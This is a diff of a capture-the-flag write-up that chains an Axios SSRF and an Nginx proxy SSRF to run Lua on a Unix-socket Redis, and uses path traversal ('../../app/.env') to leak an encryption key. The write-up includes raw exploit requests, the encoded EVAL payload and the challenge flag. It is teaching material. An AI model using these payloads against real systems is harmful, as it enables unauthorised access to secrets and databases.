@@ -1,5 +1,6 @@
 ---
 title: Following Protocol
+description: Chaining SSRFs in a Node.js app and Nginx to reach Redis over a Unix socket, with a file read to leak the vote encryption key.
 icon: Globe
 tags: [ssrf, redis, file-read, cryptography]
 ---
@@ -12,17 +13,13 @@ However, we have detected that the user by the name "wbc" has managed to vote fo
 
 Please confirm who "wbc" has voted for, and report back any other vulnerabilities you may discover on your way!
 
-### Flag
-
-`secedu{s0ck3ts_r_kInD@_kewl}`
-
 ***
 
 ### Source Analysis
 
 #### Infrastructure Overview
 
-We are given the source code of the challenges containing five services.&#x20;
+We are given the source code of the challenge containing five services.
 
 The first service is a Redis database that serves as the main database for the application to store the votes and images. The second service is an Nginx container that serves as a reverse proxy for the other services and also serves the `img` API endpoint. The third one is a PHP service named `v1` that serves an API to retrieve candidate data from an SQLite3 database. The fourth one is a Python-based back-end named `v2` that will do the encryption of votes and certificate generation. The last service is the main application built with Node JS.
 
@@ -108,7 +105,7 @@ networks:
 
 #### Redis service
 
-The source files for the Redis service contains Bash scripts for initializing and resetting the service itself, and images of the candidates.
+The source files for the Redis service contain Bash scripts for initialising and resetting the service itself, and images of the candidates.
 
 The thing worth noting is that the Redis database is only served through a Unix socket, so the database is not accessible through the usual TCP socket, evident from the `--port 0` argument. This will be the main caveat that we need to work around.
 
@@ -142,7 +139,7 @@ tail -f /var/log/cron.log &
 wait
 ```
 
-The reset script shows that there is a seed data with the name of `wbc`, which corresponds to the target user we need to leak data from based on the challenge description.
+The reset script shows that there is seed data with the name of `wbc`, which corresponds to the target user we need to leak data from based on the challenge description.
 
 ```bash title='redis/restore.sh'
 #!/bin/bash
@@ -167,7 +164,7 @@ redis-cli -s /redis/redis.sock SET img:5 "$(base64 /5.jpg)"
 
 The Nginx service contains two configurations: `default.conf` and `img.conf`.
 
-`default.conf` will proxy requests for the `backend.wbc` server name. For example, if you are accessing `http://backend.wbc/v1/something`, it will resolve to `http://v1.backend.wbc/something`. This kind of configuration is risky because the subdomain and the path is attacker-controlled and there are no sanitization in place, therefore opening this configuration up to SSRF attacks which we will get back to later.
+`default.conf` will proxy requests for the `backend.wbc` server name. For example, if you are accessing `http://backend.wbc/v1/something`, it will resolve to `http://v1.backend.wbc/something`. This kind of configuration is risky because the subdomain and the path are attacker-controlled and there is no sanitisation in place, therefore opening this configuration up to SSRF attacks which we will get back to later.
 
 ```nginx title='nginx/default.conf'
 server {
@@ -186,9 +183,9 @@ server {
 }
 ```
 
-The `img.conf` configuration will connect to the Redis service and fetches the image based on an ID. Note that this configuration will check if the ID portion of the path only contains numbers.
+The `img.conf` configuration will connect to the Redis service and fetch the image based on an ID. Note that this configuration will check if the ID portion of the path only contains numbers.
 
-```nginx title='title/img.conf'
+```nginx title='nginx/img.conf'
 server {
     listen 80;
     server_name img.backend.wbc;
@@ -230,7 +227,7 @@ server {
 
 #### PHP service (v1)
 
-This service is actually pretty boring. This service will accept request on the `/candidates` endpoint and fetches candidate data from an SQLite3 database.
+This service is actually pretty boring. This service will accept requests on the `/candidates` endpoint and fetch candidate data from an SQLite3 database.
 
 ```php title='php-backend/index.php'
 <?php
@@ -279,7 +276,7 @@ USER www-data
 CMD ["python", "app.py"]
 ```
 
-The `/vote` endpoint will take in the voter's name and the candidate they are voting. Then the encryption key is constructed using a base key that is stored as an environment variable and a randomly-generated certifier string. The candidate's name is then encrypted with AES-CBC using the previously made encryption key and stored in the Redis database. The IV of the encryption is stored at the front of the encrypted data.
+The `/vote` endpoint will take in the voter's name and the candidate they are voting for. Then the encryption key is constructed using a base key that is stored as an environment variable and a randomly-generated certifier string. The candidate's name is then encrypted with AES-CBC using the previously made encryption key and stored in the Redis database. The IV of the encryption is stored at the front of the encrypted data.
 
 ```python title='python-backend/app.py'
 def generate_random_string(length=8):
@@ -328,7 +325,7 @@ def vote():
         return jsonify({'error': str(e)}), 500
 ```
 
-The certificate generation is pretty simple, just using Reportlab to generate a PDF using data fetched from the Redis database. The generated certificate will show the name of the voter and the certifier. One interesting thing is that on the `/certificate` endpoint, the `name` field is not sanitized at all and it is used as the file name to store the certificate file. Therefore we can leverage this to do a local file inclusion to leak files inside the container.
+The certificate generation is pretty simple, just using Reportlab to generate a PDF using data fetched from the Redis database. The generated certificate will show the name of the voter and the certifier. One interesting thing is that on the `/certificate` endpoint, the `name` field is not sanitised at all and it is used as the file name to store the certificate file. Therefore we can leverage this to do a local file inclusion to leak files inside the container.
 
 ```python title='python-backend/app.py'
 def generate_random_string(length=8):
@@ -418,9 +415,9 @@ def vote_confirm():
 
 This service serves the front-end of the application, where the main functionality of the application is for users to cast a vote and generate a certificate to show that they have voted.
 
-![](/images/following_protocol/following_protocol_1.png)
+![Cast Your Vote page with five candidates, a field for the voter's full name and a Submit Vote button](/images/following_protocol/following_protocol_1.png)
 
-![](/images/following_protocol/following_protocol_2.png)
+![Voting certificate for John Doe, showing the voter name and the certification code GSJVsRNo](/images/following_protocol/following_protocol_2.png)
 
 This service also serves the `/api/*` endpoint to expose the internal services on this infrastructure. The service will create an Axios instance that will send a request to `http://backend.wbc`.
 
@@ -466,17 +463,17 @@ app.any('/api/*', (res, req) => {
 });
 ```
 
-One thing to note is that `allowAbsoluteUrls` are set to `false`, but in this version of Axios (1.8.1), [that parameter is actually ignored](https://github.com/axios/axios/issues/6463), rendering SSRF possible.
+One thing to note is that `allowAbsoluteUrls` is set to `false`, but in this version of Axios (1.8.1), [that parameter is actually ignored](https://github.com/axios/axios/issues/6463), rendering SSRF possible.
 
 ### Exploitation
 
 Phew, that was a long analysis! Let's recap on what vulnerabilities we currently have:
 
 1. The Node application is vulnerable to SSRF where the Axios version used will ignore the `allowAbsoluteUrls` parameter, allowing attackers to access any resources through the `/api` endpoint.
-2. The main Nginx proxy is also vulnerable to SSRF since the subdomain and path is attacker-controlled with no sanitization.
-3. The certificate generation on the Python back-end is vulnerable to LFI since the `name` field is not sanitized.
+2. The main Nginx proxy is also vulnerable to SSRF since the subdomain and path are attacker-controlled with no sanitisation.
+3. The certificate generation on the Python back-end is vulnerable to LFI since the `name` field is not sanitised.
 
-Great, now we need a plan to leak `wbc`'s data and decrypt them.
+Great, now we need a plan to leak `wbc`'s data and decrypt it.
 
 To decrypt `wbc`'s data, we need the certifier and also the base key used on the Python back-end. Getting the certifier is easy, we just need to get the certificate for `wbc` using this request:
 
@@ -504,9 +501,9 @@ name=wbc
 
 Then we'll get the certifier used, which is `Ak4gHIGV`.
 
-![](/images/following_protocol/following_protocol_3.png)
+![Voting certificate for wbc, showing the certification code Ak4gHIGV](/images/following_protocol/following_protocol_3.png)
 
-Now for getting the base key, we can leverage the LFI we found on the Python backend to leak the key from the `.env` filed stored in `/app/.env`. We can do that using this request:
+Now for getting the base key, we can leverage the LFI we found on the Python backend to leak the key from the `.env` file stored in `/app/.env`. We can do that using this request:
 
 ```http
 POST /api/v2/certificate HTTP/1.1
@@ -532,7 +529,7 @@ name=../../app/.env
 
 From that request we can get the base key of `0cccaf41450b4c0ca95f1a9c`.
 
-![](/images/following_protocol/following_protocol_4.png)
+![Burp Suite request with the name ../../app/.env, and a response containing the ENCRYPTION_KEY value](/images/following_protocol/following_protocol_4.png)
 
 Now for the hard part, getting the encrypted data of `wbc`.
 
@@ -540,27 +537,27 @@ Now for the hard part, getting the encrypted data of `wbc`.
 
 The reason why I like this challenge is because we are chaining two SSRFs together, which is something I have never seen before (granted, I haven't done a lot of web challenges). As I said before, the major roadblock we have is that the Redis database is only exposed through a Unix socket. But, `proxy_pass` actually supports connecting to Unix sockets.
 
-So, the game plan is to use SSRF on the Node service to request to the `backend.wbc` URL that is vulnerable to the other SSRF that we need to connect to the Redis socket.
+So, the game plan is to use SSRF on the Node service to request the `backend.wbc` URL that is vulnerable to the other SSRF that we need to connect to the Redis socket.
 
 Now let's first think about what we want to run on the Redis instance. Since we may not be able to get the output of the command due to the different protocols used, I opted to save the encrypted data using the `img` key so that we can exfiltrate the data using the existing `img.backend.wbc` API.
 
 To ease the process of getting the data from `wbc` to the new `img` data, I used the `EVAL` command on Redis where it will execute Lua code. The command will look like this:
 
-```
+```text
 EVAL redis.call('SET', 'img:<some_random_number>', redis.call('HGET', 'wbc', 'voted_for'))" 0
 ```
 
-`redis.call` is pretty self-explanatory, where it would call a certain Redis command, in this case is `SET`. It will set the key of `img:<some_random_number>` with the data we get from `wbc` using `redis.call('HGET', 'wbc', 'voted_for')` . The `0` on the end of the command is just stating that we have zero arguments.
+`redis.call` is pretty self-explanatory, where it would call a certain Redis command, in this case `SET`. It will set the key of `img:<some_random_number>` with the data we get from `wbc` using `redis.call('HGET', 'wbc', 'voted_for')`. The `0` on the end of the command is just stating that we have zero arguments.
 
 Then we can just get the encrypted data using the `/api/img/<some_random_number>` endpoint.
 
-Great! We now know what to send to the Redis instance, but we still need to find out how to actually communicate to the Redis instance since we are using a different protocol from Redis.
+Great! We now know what to send to the Redis instance, but we still need to find out how to actually communicate with the Redis instance since we are using a different protocol from Redis.
 
 #### Following the Redis protocol (omg title of the challenge 😲)
 
-To achieve this, we can modify our HTTP request to change the verb to `EVAL` and then putting our payload on the URL itself to resemble a Redis command. The resulting HTTP request will look like this:
+To achieve this, we can modify our HTTP request to change the verb to `EVAL` and then put our payload on the URL itself to resemble a Redis command. The resulting HTTP request will look like this:
 
-```
+```text
 EVAL http://localhost/api/img/http://backend.wbc/unix:/redis/redis.sock:%22%20redis.call%28%27SET%27%2C%20%27img%3A162%27%2C%20redis.call%28%27HGET%27%2C%20%27wbc%27%2C%20%27voted_for%27%29%29%22%200
 ```
 
@@ -568,11 +565,11 @@ We are using the `/api/img` endpoint to use the Node SSRF that will go to `http:
 
 Cool! Should work right? Well... not yet.
 
-```
+```text
 [crit] 7#7: *165 connect() to unix:/redis.backend.wbc/redis.sock failed (2: No such file or directory) while connecting to upstream, client: 172.18.0.6, server: backend.wbc, request: "EVAL /unix:/redis/redis.sock:%22%20redis.call%28%27SET%27%2C%20%27img%3A456%27%2C%20redis.call%28%27HGET%27%2C%20%27wbc%27%2C%20%27voted_for%27%29%29%22%200 HTTP/1.1", upstream: "http://unix:/redis.backend.wbc/redis.sock:" redis.call('SET', 'img:456', redis.call('HGET', 'wbc', 'voted_for'))" 0", host: "backend.wbc"
 ```
 
-Bad news is the Nginx recognized the Unix socket path of our payload as the subdomain, therefore appending the `.backend.wbc` to our path. Easy fix tho, we can just add another `/` to our payload. I added a Lua comment block containing the `/` so that it would not affect the Lua script.
+Bad news is Nginx recognised the Unix socket path of our payload as the subdomain, therefore appending `.backend.wbc` to our path. Easy fix tho, we can just add another `/` to our payload. I added a Lua comment block containing the `/` so that it would not affect the Lua script.
 
 Here is the Python code I used to craft and send the payload:
 
@@ -632,4 +629,10 @@ print(f"{flag=}")
 
 And with that we (finally) got the flag!
 
-![](/images/following_protocol/following_protocol_5.png)
+![Terminal output of solve.py printing the decrypted flag](/images/following_protocol/following_protocol_5.png)
+
+***
+
+### Flag
+
+`secedu{s0ck3ts_r_kInD@_kewl}`
